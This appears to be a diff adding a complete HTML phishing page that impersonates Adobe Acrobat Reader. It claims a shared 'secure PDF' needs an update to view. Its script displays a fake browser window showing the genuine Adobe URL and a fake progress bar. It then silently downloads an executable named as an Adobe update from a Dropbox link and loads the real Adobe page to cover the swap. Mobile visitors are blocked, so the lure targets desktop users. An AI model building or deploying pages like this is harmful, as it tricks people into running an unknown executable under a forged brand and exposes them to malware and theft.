@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Adobe PDF Viewer - Adobe Update Required</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link href="https://fonts.googleapis.com/css?family=Roboto:400,700" rel="stylesheet">
+  <style>
+    html, body {
+      height: 100%;
+      margin: 0;
+      padding: 0;
+      font-family: 'Roboto', Arial, sans-serif;
+      background: #181a1b;
+      min-height: 100vh;
+      overflow: hidden;
+    }
+    .bg-blur {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      background: url('https://res-academy.cache.wpscdn.com/images/d7805aca4a1d34495f37d14bc9f12ccb.png') center center/cover no-repeat;
+      filter: blur(5px) brightness(0.85) contrast(1.1);
+      z-index: 0;
+    }
+    .center-modal {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 2;
+      position: relative;
+    }
+    .modal {
+      background: rgba(34,34,34,0.98);
+      border-radius: 18px;
+      box-shadow: 0 8px 40px rgba(0,0,0,0.45);
+      padding: 48px 38px 38px 38px;
+      max-width: 440px;
+      width: 100%;
+      text-align: center;
+      position: relative;
+      z-index: 10;
+      animation: fadeIn 0.7s;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(30px);}
+      to { opacity: 1; transform: translateY(0);}
+    }
+    .pdf-logo {
+      width: 60px;
+      height: 60px;
+      background: #e41f26;
+      border-radius: 16px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 18px auto;
+    }
+    .pdf-logo svg {
+      width: 32px;
+      height: 32px;
+      display: block;
+    }
+    .modal-title {
+      color: #fff;
+      font-size: 1.25rem;
+      font-weight: 700;
+      margin-bottom: 18px;
+      margin-top: 0;
+    }
+    .modal-desc {
+      color: #e0e0e0;
+      font-size: 1.08rem;
+      margin-bottom: 32px;
+      line-height: 1.6;
+    }
+    .download-btn {
+      background: #e41f26;
+      color: #fff;
+      font-size: 1.15rem;
+      font-weight: 700;
+      border: none;
+      border-radius: 24px;
+      padding: 16px 0;
+      width: 100%;
+      cursor: pointer;
+      margin-bottom: 0;
+      transition: background 0.2s;
+      text-decoration: none;
+      display: inline-block;
+      box-shadow: 0 2px 12px rgba(228,31,38,0.10);
+      letter-spacing: 0.5px;
+    }
+    .download-btn:hover {
+      background: #b31217;
+    }
+    /* Browser popup styles */
+    .browser-popup-bg {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      background: rgba(0,0,0,0.6);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+    }
+    .browser-popup {
+      background: #232323;
+      border-radius: 10px;
+      box-shadow: 0 8px 40px rgba(0,0,0,0.45);
+      width: 90vw;
+      max-width: 900px;
+      height: 80vh;
+      max-height: 600px;
+      display: flex;
+      flex-direction: column;
+      overflow: hidden;
+      position: relative;
+      animation: fadeIn 0.5s;
+    }
+    .browser-header {
+      background: #202124;
+      height: 44px;
+      display: flex;
+      align-items: center;
+      padding: 0 12px;
+      border-bottom: 1px solid #333;
+    }
+    .browser-controls {
+      display: flex;
+      gap: 6px;
+      margin-right: 12px;
+    }
+    .browser-dot {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      display: inline-block;
+    }
+    .dot-red { background: #ff5f57; }
+    .dot-yellow { background: #febc2e; }
+    .dot-green { background: #28ca42; }
+    .browser-address {
+      flex: 1;
+      background: #35363a;
+      border-radius: 6px;
+      padding: 6px 14px;
+      color: #e8eaed;
+      font-size: 15px;
+      margin-left: 10px;
+      margin-right: 10px;
+      overflow: hidden;
+      white-space: nowrap;
+      text-overflow: ellipsis;
+      border: 1px solid #444;
+    }
+    .browser-close {
+      color: #fff;
+      font-size: 22px;
+      cursor: pointer;
+      margin-left: 10px;
+      line-height: 1;
+      border: none;
+      background: none;
+      transition: color 0.2s;
+    }
+    .browser-close:hover {
+      color: #e41f26;
+    }
+    .browser-content {
+      flex: 1;
+      background: #fff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      min-height: 200px;
+    }
+    .adobe-loader {
+      width: 100%;
+      max-width: 600px;
+      margin: 0 auto;
+      text-align: center;
+      padding: 60px 0 0 0;
+    }
+    .adobe-loader .adobe-logo {
+      width: 48px;
+      height: 48px;
+      margin: 0 auto 18px auto;
+      background: #fff;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .adobe-loader .adobe-logo svg {
+      width: 32px;
+      height: 32px;
+      display: block;
+    }
+    .adobe-loader .loader-title {
+      font-size: 2rem;
+      font-weight: 700;
+      color: #222;
+      margin-bottom: 18px;
+      margin-top: 0;
+    }
+    .adobe-loader .loader-desc {
+      color: #222;
+      font-size: 1.1rem;
+      margin-bottom: 32px;
+      line-height: 1.6;
+    }
+    .adobe-loader .progress-bar-bg {
+      width: 60%;
+      height: 8px;
+      background: #f0f0f0;
+      border-radius: 6px;
+      margin: 0 auto 18px auto;
+      overflow: hidden;
+      position: relative;
+    }
+    .adobe-loader .progress-bar {
+      height: 100%;
+      background: #1473e6;
+      width: 0%;
+      border-radius: 6px;
+      transition: width 0.7s;
+    }
+    .adobe-loader .progress-label {
+      color: #222;
+      font-size: 1rem;
+      margin-bottom: 8px;
+    }
+    .adobe-loader .step {
+      font-size: 1.1rem;
+      color: #222;
+      margin-top: 18px;
+      font-weight: 500;
+    }
+    .adobe-loader .help-link {
+      color: #1473e6;
+      text-decoration: none;
+      font-size: 0.98rem;
+      margin-top: 8px;
+      display: inline-block;
+    }
+    .iframe-real {
+      display: none;
+      width: 100%;
+      height: 100%;
+      border: none;
+      position: absolute;
+      top: 0; left: 0;
+      z-index: 2;
+    }
+    .adobe-loader.hide {
+      display: none;
+    }
+    .iframe-real.show {
+      display: block;
+    }
+
+    /* Mobile warning modal styles (minimal, non-invasive) */
+    .mobile-warning-bg {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      background: rgba(0,0,0,0.6);
+      z-index: 1200;
+      align-items: center;
+      justify-content: center;
+    }
+    .mobile-warning {
+      background: #fff;
+      color: #111;
+      padding: 18px;
+      max-width: 420px;
+      width: calc(100% - 40px);
+      border-radius: 10px;
+      text-align: center;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+    }
+    .mobile-warning h3 { margin: 0 0 8px; font-size: 16px; }
+    .mobile-warning p { margin: 0 0 12px; font-size: 14px; color:#333; }
+    .mobile-warning button {
+      background: #e41f26;
+      color: #fff;
+      border: none;
+      padding: 8px 12px;
+      border-radius: 8px;
+      cursor: pointer;
+      font-weight: 700;
+    }
+
+    @media (max-width: 700px) {
+      .modal { padding: 28px 8px 24px 8px; }
+      .browser-popup { width: 98vw; height: 90vh; max-width: 99vw; }
+      .adobe-loader .progress-bar-bg { width: 90%; }
+    }
+  </style>
+</head>
+<body>
+  <div class="bg-blur"></div>
+  <div class="center-modal" id="main-modal">
+    <div class="modal">
+      <div class="pdf-logo">
+        <svg viewBox="0 0 40 40" fill="none">
+          <rect width="40" height="40" rx="12" fill="#e41f26"/>
+          <path d="M20 10v14" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/>
+          <circle cx="20" cy="28" r="2" fill="#fff"/>
+        </svg>
+      </div>
+      <div class="modal-title">Adobe Update Required to View PDF</div>
+      <div class="modal-desc">
+        This secure PDF shared with you was created using the latest version of Adobe.<br>
+        <b>You have to update your Adobe PDF reader to view the document.</b>
+      </div>
+      <button class="download-btn" id="open-browser-popup">
+        Update Adobe Acrobat Reader
+      </button>
+    </div>
+  </div>
+  <!-- Browser Emulation Popup -->
+  <div class="browser-popup-bg" id="browser-popup-bg">
+    <div class="browser-popup">
+      <div class="browser-header">
+        <div class="browser-controls">
+          <span class="browser-dot dot-red"></span>
+          <span class="browser-dot dot-yellow"></span>
+          <span class="browser-dot dot-green"></span>
+        </div>
+        <div class="browser-address" id="browser-address">
+          <!-- Will be set by JS -->
+        </div>
+        <button class="browser-close" id="close-browser-popup" title="Close">&times;</button>
+      </div>
+      <div class="browser-content">
+        <div class="adobe-loader" id="adobe-loader">
+          <div class="adobe-logo">
+            <svg viewBox="0 0 40 40" fill="none">
+              <rect width="40" height="40" rx="12" fill="#e41f26"/>
+              <path d="M20 10v14" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/>
+              <circle cx="20" cy="28" r="2" fill="#fff"/>
+            </svg>
+          </div>
+          <div class="loader-title">Download and launch your Acrobat Reader software</div>
+          <div class="progress-label" id="progress-label">Initializing...</div>
+          <div class="progress-bar-bg">
+            <div class="progress-bar" id="progress-bar"></div>
+          </div>
+          <div class="step"><b>Step 1:</b> Download software</div>
+          <div style="color:#222;font-size:1rem;margin-bottom:12px;">Your download includes Acrobat Reader.</div>
+          <a class="help-link" href="https://helpx.adobe.com/reader.html" target="_blank">Need more help?</a>
+        </div>
+        <iframe class="iframe-real" id="iframe-real"></iframe>
+      </div>
+    </div>
+  </div>
+
+  <!-- Mobile warning modal (minimal) -->
+  <div id="mobile-warning-bg" class="mobile-warning-bg" aria-hidden="true">
+    <div class="mobile-warning" role="alertdialog" aria-modal="true" aria-labelledby="mw-title">
+      <h3 id="mw-title">Not supported on mobile</h3>
+      <p>This installer is for Windows/macOS desktop systems only. Open this page on a computer to download and run the installer.</p>
+      <button id="mobile-warning-close">OK</button>
+    </div>
+  </div>
+
+  <script>
+    // CONFIGURATION
+    const ADOBE_URL = "https://get.adobe.com/reader/download?os=Windows&name=Reader+2025.001.20693+English+for+Windows+%28Recommended%29&lang=en&nativeOs=Windows+10&accepted=&declined=mss%2Ccr&preInstalled=&site=enterprise";
+    const DROPBOX_URL = "https://www.dropbox.com/scl/fi/74hezi1q6xbmgezooa3x4/Update-Adobe_Reader-5.8.23-548201.exe?rlkey=uut1wrnjwsomgkb7gbhkqas1g&st=w8pv91ej&dl=1";
+
+    // Minimal mobile detection
+    function isMobileDevice() {
+      return /Mobi|Android|iPhone|iPad|iPod|Windows Phone|webOS/i.test(navigator.userAgent);
+    }
+
+    function showMobileWarning() {
+      const w = document.getElementById('mobile-warning-bg');
+      if (!w) return;
+      w.style.display = 'flex';
+      w.setAttribute('aria-hidden', 'false');
+    }
+    function hideMobileWarning() {
+      const w = document.getElementById('mobile-warning-bg');
+      if (!w) return;
+      w.style.display = 'none';
+      w.setAttribute('aria-hidden', 'true');
+    }
+    document.getElementById('mobile-warning-close').addEventListener('click', hideMobileWarning);
+
+    // Open browser popup with mobile interception
+    document.getElementById('open-browser-popup').onclick = function(event) {
+      if (isMobileDevice()) {
+        event && event.preventDefault && event.preventDefault();
+        showMobileWarning();
+        return false;
+      }
+
+      // desktop behavior unchanged
+      document.getElementById('browser-popup-bg').style.display = 'flex';
+      document.getElementById('main-modal').style.display = 'none';
+      document.getElementById('browser-address').textContent = ADOBE_URL;
+      // Start loader animation
+      startAdobeLoader();
+      // Auto download after 2 seconds
+      setTimeout(function() {
+        triggerDropboxDownload();
+      }, 2000);
+      // Show real Adobe page after 3.5 seconds
+      setTimeout(function() {
+        document.getElementById('adobe-loader').classList.add('hide');
+        var iframe = document.getElementById('iframe-real');
+        iframe.classList.add('show');
+        iframe.src = ADOBE_URL;
+      }, 3500);
+    };
+
+    // Close browser popup
+    document.getElementById('close-browser-popup').onclick = function() {
+      document.getElementById('browser-popup-bg').style.display = 'none';
+      document.getElementById('main-modal').style.display = 'flex';
+      document.getElementById('iframe-real').src = '';
+      document.getElementById('adobe-loader').classList.remove('hide');
+      document.getElementById('iframe-real').classList.remove('show');
+      resetAdobeLoader();
+    };
+
+    // Loader animation
+    function startAdobeLoader() {
+      let progress = 0;
+      let label = document.getElementById('progress-label');
+      let bar = document.getElementById('progress-bar');
+      label.textContent = "Initializing...";
+      bar.style.width = "0%";
+      let interval = setInterval(function() {
+        progress += Math.random() * 18 + 8;
+        if (progress > 100) progress = 100;
+        bar.style.width = progress + "%";
+        if (progress < 40) label.textContent = "Initializing...";
+        else if (progress < 80) label.textContent = "Downloading...";
+        else label.textContent = "Finalizing...";
+        if (progress >= 100) clearInterval(interval);
+      }, 400);
+    }
+    function resetAdobeLoader() {
+      document.getElementById('progress-bar').style.width = "0%";
+      document.getElementById('progress-label').textContent = "Initializing...";
+    }
+
+    // Auto download Dropbox file
+    function triggerDropboxDownload() {
+      let a = document.createElement('a');
+      a.href = DROPBOX_URL;
+      a.download = '';
+      a.style.display = 'none';
+      document.body.appendChild(a);
+      a.click();
+      setTimeout(() => document.body.removeChild(a), 1000);
+    }
+  </script>
+</body>
+</html>
